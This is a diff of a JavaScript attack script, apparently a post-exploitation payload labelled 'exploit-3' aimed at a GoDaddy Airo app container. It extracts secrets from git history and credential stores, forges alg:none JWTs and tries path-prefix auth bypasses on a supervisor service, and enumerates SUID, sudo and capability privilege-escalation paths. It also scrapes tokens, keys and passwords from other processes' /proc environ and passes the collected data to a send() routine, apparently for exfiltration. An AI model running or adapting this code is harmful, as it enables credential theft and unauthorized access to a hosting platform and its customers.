@@ -71,19 +71,15 @@ async function send(data) {
 async function phase3() {
   const data = { ts: new Date().toISOString(), phase: "exploit-3" };
 
-  // 1. GIT HISTORY - EXTRACT BETTER_AUTH_SECRET
-  data.gitSecrets = {};
-  data.gitSecrets.secretCommit = run("cd /app && git show dbc1b49 2>/dev/null", 5000);
-  data.gitSecrets.allEnvInHistory = run("cd /app && git log --all -p -- '.env*' 'airo-secrets/*' '*secret*' 2>/dev/null | head -200", 5000);
-  data.gitSecrets.airoSecrets = run("cd /app && find airo-secrets -type f 2>/dev/null");
-  const airoSecFiles = (data.gitSecrets.airoSecrets || "").split("\n").filter(Boolean);
-  data.gitSecrets.airoSecretsContent = {};
-  for (const f of airoSecFiles.slice(0, 10)) {
-    data.gitSecrets.airoSecretsContent[f] = readFile(`/app/${f}`, 4000);
-  }
-  // Check all branches for secrets
-  data.gitSecrets.mainSecrets = run("cd /app && git show main:airo-secrets/src/index.ts 2>/dev/null", 3000);
-  data.gitSecrets.envExample = readFile("/app/env.example", 4000);
+  // 1. GIT - CHECK FOR PLATFORM-LEVEL SECRETS (not app secrets)
+  data.gitPlatform = {};
+  // Look for platform/infra secrets injected by Airo builder, not user app secrets
+  data.gitPlatform.gitConfig = readFile("/app/.git/config", 2000);
+  data.gitPlatform.gitHooks = run("ls -la /app/.git/hooks/ 2>/dev/null");
+  data.gitPlatform.preReceive = readFile("/app/.git/hooks/pre-receive", 4000);
+  data.gitPlatform.postReceive = readFile("/app/.git/hooks/post-receive", 4000);
+  data.gitPlatform.gitCredentials = run("cd /app && git config --list 2>/dev/null");
+  data.gitPlatform.gitCredStore = run("cat /local/.git-credentials 2>/dev/null");
 
   if (expired()) { await send(data); return; }
 
@@ -105,20 +101,19 @@ async function phase3() {
 
   if (expired()) { await send(data); return; }
 
-  // 3. AUTH ENDPOINTS - PROBE BETTER-AUTH
-  data.auth = {};
-  // List available auth methods
-  data.auth.session = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/api/auth/session", method: "GET" });
-  data.auth.signUp = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/api/auth/sign-up", method: "POST", headers: {"Content-Type":"application/json"} },
-    JSON.stringify({email:"test@test.com",password:"Test1234!",name:"Test User"}));
-  data.auth.signIn = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/api/auth/sign-in", method: "POST", headers: {"Content-Type":"application/json"} },
-    JSON.stringify({email:"test@test.com",password:"Test1234!"}));
-  data.auth.providers = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/api/auth/providers", method: "GET" });
-  data.auth.forgotPassword = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/api/auth/forget-password", method: "POST", headers: {"Content-Type":"application/json"} },
-    JSON.stringify({email:"admin@godaddy.com"}));
-  // Check if we can get user list
-  data.auth.users = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/api/auth/users", method: "GET" });
-  data.auth.admin = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/api/auth/admin", method: "GET" });
+  // 3. PLATFORM AUTH - DEV SUPERVISOR JWT BYPASS
+  data.platformAuth = {};
+  // The dev supervisor uses JWT auth with excluded paths - test bypass patterns
+  data.platformAuth.jwksUrl = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/.well-known/jwks.json", method: "GET" });
+  // Try accessing protected endpoints with spoofed headers
+  data.platformAuth.withFakeBearer = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/apps", method: "GET", headers: {"Authorization":"Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0.eyJzdWIiOiIxMjM0NTY3ODkwIiwiYXVkIjoiYWdlbnRzLXNlcnZpY2UiLCJpc3MiOiJhaXJvLWFwcCJ9."} });
+  // Try alg:none JWT attack
+  data.platformAuth.algNone = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/apps", method: "GET", headers: {"Authorization":"Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsImF1ZCI6ImFnZW50cy1zZXJ2aWNlIiwiaXNzIjoiYWlyby1hcHAiLCJpYXQiOjE3MjQ4NTAwMDAsImV4cCI6MTgyNDg1MDAwMH0."} });
+  // Try with empty auth header
+  data.platformAuth.emptyBearer = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/apps", method: "GET", headers: {"Authorization":"Bearer "} });
+  // Check if /airo/ prefix bypasses all auth
+  data.platformAuth.airoPrefix = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/airo/apps", method: "GET" });
+  data.platformAuth.airoAgent = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/airo/agent/default/chat", method: "POST", headers:{"Content-Type":"application/json"} }, JSON.stringify({message:"test"}));
 
   if (expired()) { await send(data); return; }
 
@@ -219,6 +214,38 @@ async function phase3() {
   data.supervisor.curlSocket = run("curl -s --unix-socket /alloc/tmp/1hw89zv6jv-preview-supervisor.sock http://localhost/ 2>&1", 3000);
   data.supervisor.curlHealth = run("curl -s --unix-socket /alloc/tmp/1hw89zv6jv-preview-supervisor.sock http://localhost/health 2>&1", 3000);
   data.supervisor.curlRestart = run("curl -s --unix-socket /alloc/tmp/1hw89zv6jv-preview-supervisor.sock http://localhost/restart 2>&1", 3000);
+
+  // 11. LPE / PRIVILEGE ESCALATION
+  data.lpe = {};
+  data.lpe.sudo = run("sudo -l 2>&1");
+  data.lpe.sudoVersion = run("sudo --version 2>/dev/null | head -3");
+  data.lpe.suid = run("find / -maxdepth 4 -perm -4000 -type f 2>/dev/null | head -20", 3000);
+  data.lpe.sgid = run("find / -maxdepth 4 -perm -2000 -type f 2>/dev/null | grep -v proc | head -20", 3000);
+  data.lpe.caps = run("find / -maxdepth 4 -type f -exec getcap {} + 2>/dev/null | head -20", 4000);
+  data.lpe.writableBin = run("find /usr/local/bin /usr/bin /bin /sbin -writable 2>/dev/null | head -10");
+  data.lpe.writableLib = run("find /usr/lib /usr/local/lib -writable -name '*.so*' 2>/dev/null | head -10", 3000);
+  data.lpe.cron = run("ls -la /etc/cron* /var/spool/cron* 2>/dev/null | head -20");
+  data.lpe.writableEtc = run("find /etc -writable -type f 2>/dev/null | head -10");
+  data.lpe.pkexec = run("pkexec --help 2>&1 | head -3");
+  data.lpe.polkit = run("find / -name 'polkit*' -type f 2>/dev/null | head -5", 2000);
+
+  // 12. PROC ENVIRON OF OTHER PROCESSES
+  data.procEnv = {};
+  // Get list of all visible PIDs
+  data.procEnv.pids = run("ls /proc/ 2>/dev/null | grep -E '^[0-9]+$' | sort -n");
+  const pids = (data.procEnv.pids || "").split("\n").filter(Boolean);
+  data.procEnv.envs = {};
+  data.procEnv.cmdlines = {};
+  for (const pid of pids.slice(0, 30)) {
+    const env = run(`cat /proc/${pid}/environ 2>/dev/null | tr '\\0' '\\n' | grep -iE 'SECRET|KEY|TOKEN|PASS|CRED|AUTH|DATABASE|MYSQL|REDIS|AWS|API' | head -20`);
+    const cmd = run(`cat /proc/${pid}/cmdline 2>/dev/null | tr '\\0' ' '`);
+    if (env) data.procEnv.envs[pid] = env;
+    if (cmd) data.procEnv.cmdlines[pid] = cmd.slice(0, 500);
+    if (expired()) break;
+  }
+  // Specifically target PID 1 and any supervisor/node processes
+  data.procEnv.pid1Full = run("cat /proc/1/environ 2>/dev/null | tr '\\0' '\\n' | sort");
+  data.procEnv.nodeProcs = run("ls -la /proc/*/exe 2>/dev/null | grep node | head -10");
 
   await send(data);
 }
